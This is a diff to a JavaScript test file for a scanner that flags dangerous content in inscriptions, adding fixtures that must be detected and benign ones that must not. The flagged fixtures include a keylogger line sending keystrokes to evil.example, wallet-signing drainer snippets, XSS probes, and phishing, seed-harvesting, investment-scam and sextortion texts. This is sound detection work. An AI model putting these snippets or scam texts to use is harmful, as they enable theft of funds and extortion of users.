@@ -155,6 +155,20 @@ add('personal', 'a working 24-word seed phrase on a page', 'text/html', '<p>seed
 add('personal', 'a seed phrase hidden in base64', 'text/plain', 'x: ' + b64('legal winner thank year wave sausage worth useful legal winner thank yellow'));
 add('adult', 'sexually explicit words', 'text/plain', Buffer.from('ZnJlZSBwb3JuIHZpZGVvcyBhbmQgaG90IG51ZGVzIGF0IGh0dHA6Ly94LmV4YW1wbGU=', 'base64').toString());
 add('adult', 'sexually explicit words on a page, in tags', 'text/html', '<p>' + tags(Buffer.from('aG90IG51ZGVzIGFuZCBibG93am9iIHZpZHM=', 'base64').toString()) + '</p>');
+// ---- (3.0.0) coins taken from a wallet, scripts in files that say they are words, and tricks that were missed. Shapes only: none of these works ----
+add('scam', 'code that asks for a signature, with a thief\'s own words in it', 'text/plain', '<script>var CONFIG={ATTACKER_ADDRESS:"x"};async function go(){const r=await parent.unisat.signPsbt(p)}</script>');
+add('scam', 'the wallet of the page around it, and an open signature', 'text/html', '<script>const w=window.parent;const u=w.unisat;await u.signPsbt(p,{toSignInputs:[{index:0,sighashTypes:[0x83]}]});w.unisat</script>');
+add('code', 'reaches for the wallet of the page around it', 'text/html', '<script>const a=await top.okxwallet.bitcoin.getAccounts()</script>');
+add('code', 'the same, its name in brackets and pieces', 'text/html', '<script>window.top["uni"+"sat"].getAccounts()</script>');
+add('code', 'reaches into the page around it', 'text/html', '<script>parent.document.body.innerHTML="x"</script>');
+add('code', 'sends out what you type', 'text/html', '<script>addEventListener("keydown",e=>fetch("https://evil.example/k?"+e.key))</script>');
+add('code', 'a script in a plain text file', 'text/plain', '<script>alert(1)</script>');
+add('code', 'a script in a picture\'s error handler, as text', 'text/plain', '"><img src=x onerror=alert(1)>');
+add('code', 'a script in a name (JSON)', 'application/json', '{"name":"<svg onload=alert(1)>"}');
+add('scam', 'false news from a wallet maker', 'text/plain', 'Ledger security notice: your device is affected. Update your firmware at ledger-help.example.com and verify your wallet.');
+add('scam', '"enter your 24 words"', 'text/plain', 'To finish, enter your 24 words below.');
+add('scam', 'easy money', 'text/plain', 'Guaranteed profit! Invest 0.01 BTC and earn 0.1 BTC every day.');
+add('scam', 'blackmail', 'text/plain', 'I recorded you through your webcam. Pay 0.05 BTC or I will send it to all your contacts.');
 for (const c of cases) {
   const text = Buffer.isBuffer(c.body) ? SR.decode(c.body, c.type).text : c.body; let finds = [];
   try { finds = SR.read(c.type, text, 'test'); } catch (e) { finds = []; console.log('ERROR ' + c.name + ': ' + e); }
@@ -177,6 +191,23 @@ const clean = [
   ['12 seed-list words that fail the check', 'text/plain', 'legal winner thank year wave sausage worth useful legal winner thank zoo'], ['one rude word', 'text/plain', 'what the fuck is this token'],
   ['words that only sound rude', 'text/plain', 'Sex education matters. A cock crowed at dawn and Dick went home to Essex.'],
   ['a sat number and a time', 'text/plain', 'sat 1488000000000000 mined 2009-01-12, see block 170'], ['numbers that look like a card but fail its check', 'text/plain', 'order 4539 1488 0343 6468 shipped']];
+// (3.0.0) each of these was marked in a month of real blocks (20 Nov to 23 Dec 2026: 367,106 inscriptions), and none of them is a danger
+clean.push(['the flag of England', 'text/plain', 'Come on \u{1F3F4}\u{E0067}\u{E0062}\u{E0065}\u{E006E}\u{E0067}\u{E007F}'],
+  ['a game with moves for AI agents', 'text/html', '<script>/* for an AI agent: the same moves a person makes */ window.agent = {drag: f}; const h = () => window.agent.drag(1);</script>'],
+  ['a page that says it has a kit for AI agents', 'text/html', '<div hidden>For AI agents: this page has a kit for you. Call window.agent.help()</div>'],
+  ['a page\'s own address (canonical link)', 'text/html', '<link rel="canonical" href="https://example.com/a"><link rel="alternate" href="https://example.com/b">'],
+  ['a link to ordinals.com', 'text/html', '<script>a.href="https://ordinals.com/inscription/"+id</script>'],
+  ['a hello to the page around it', 'text/html', '<script>if(parent!==window)parent.postMessage({ready:1},"*")</script>'],
+  ['the end of a do ... while (true)', 'text/javascript', 'function f(){ do { x++; if (x > 5) break; } while (true); return x }\nconst b = () => f();'],
+  ['a program\'s source kept as a drawing', 'image/svg+xml', '<svg xmlns="http://www.w3.org/2000/svg"><text>void _exit(int code) { while(1); }\n// Do not import private keys. No-op if the wallet is locked.\n{"NONE", SIGHASH_NONE}, assert_equal(x, "cHNidP8BAHECAAAAAeJQY2VLRtutKgQYFUajEKpjFfl0Uyrm6x23OumDpe/4AQAAAAD/////AkxREgEAAAAA")\n// a repeat would leak the secret key. Don\'t warn about unknown rules below this height.</text></svg>'],
+  ['a 3D model\'s numbers', 'application/json', '{"bufferViews":[{"byteOffset":1488,"byteLength":1488,"target":34962}],"asset":{"version":"2.0"}}'],
+  ['Thoreau on cracks in a wall', 'text/plain', 'The house was cool enough, because of the numerous chinks between the boards.'],
+  ['a story with bundles of sticks', 'text/plain', Buffer.from('SGUgb3BlbmVkIHRoZSBmYWdnb3QsIHRvb2sgdGhlIHN0aWNrcyBvbmUgYnkgb25lLCBhbmQgYnJva2UgdGhlbSBlYXNpbHku', 'base64').toString()],
+  ['a Lithuanian word that holds "matomo"', 'text/html', '<p>nebus matomos operacijos</p><script>const a=()=>1</script>'],
+  ['"a face you won\'t forget"', 'text/plain', 'A mischievous personality, and a face you won\'t forget. A proper token.'],
+  ['a guide with a heading "Instructions"', 'text/plain', '# Shop\n\n### Instructions\n\nOpen the box.'],
+  ['packed bytes that look like a postcode', 'application/json', '\u0001\ufffd=R\ufffd[\ufffd BN1 4AB YF\ufffd`b\ufffd\ufffd\u0002 a long enough line'],
+  ['a trait that ends in "Road"', 'text/plain', 'Felt Chonks #1234 Background 12 Country Road Left Car White Right']);
 for (const [name, type, body] of clean) { const f = SR.read(type, body, 'clean'); ok(f.length === 0, 'honest file, nothing marked: ' + name + (f.length ? ' (marked: ' + f.map(x => x.kind + ' ' + x.what).join('; ') + ')' : '')); }
 
 // ---- what a finding gives, and what stays hidden ----
